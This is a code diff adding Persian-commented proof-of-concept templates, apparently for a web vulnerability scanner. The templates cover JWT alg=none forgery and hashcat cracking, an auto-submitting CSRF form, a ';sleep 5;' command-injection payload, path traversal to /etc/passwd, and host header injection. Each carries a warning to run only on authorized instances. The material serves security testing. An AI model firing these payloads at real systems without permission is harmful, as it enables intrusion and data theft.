@@ -63,6 +63,49 @@ curl -s -o /dev/null -D - --get --data-urlencode "{param}={payload}" "{target}" 
 
 # ۲) اگر Location به دامنه بیرونی اشاره کرد، یافته تأیید است.
 """,
+    "CWE-347": """# PoC — JWT (CWE-347)
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) هدر توکن را دیکد کنید (بدون کلید):
+echo '<header-b64>' | base64 -d 2>/dev/null; echo
+
+# ۲) نسخه‌ی alg=none با امضای خالی بسازید و با همان کوکی/هدر بفرستید:
+curl -s -H 'Cookie: jwt_tok=<header-b64>.<payload-b64>.' "{target}" -i | head -n 20
+
+# ۳) رمز ضعیف را با واژه‌نامه‌ی رایج حدس بزنید (hashcat -m 16500 token.jwt wordlist.txt)
+""",
+    "CWE-352": """# PoC — CSRF (CWE-352)
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# یک صفحه‌ی محلی بسازید و در حالی که در مرورگر به سایت لاگین هستید باز کنید:
+# <form method="POST" action="{target}"><input name="<param>" value="x"><input type="submit"></form>
+# <script>document.forms[0].submit()</script>
+""",
+    "CWE-78": """# PoC — Command Injection (CWE-78)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) زمان‌گیری پایه
+time curl -s --get --data-urlencode "{param}=127.0.0.1" "{target}" > /dev/null
+
+# ۲) تزریق sleep (پاسخ باید ~۵ ثانیه طول بکشد)
+time curl -s --get --data-urlencode "{param}=127.0.0.1;sleep 5;" "{target}" > /dev/null
+""",
+    "CWE-22": """# PoC — Path Traversal (CWE-22)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s --get --data-urlencode "{param}=../../../../etc/passwd" "{target}" | grep root:
+""",
+    "CWE-644": """# PoC — Host Header Injection (CWE-644)
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -H 'X-Forwarded-Host: shadowscan-probe.example' "{target}" | grep shadowscan-probe.example
+curl -s -H 'Host: shadowscan-probe.example' "{target}" | grep shadowscan-probe.example
+""",
     "CWE-538": """# PoC — افشای فایل حساس
 # هدف: {target}
 # هشدار: فقط روی نمونه مجاز اجرا کنید.
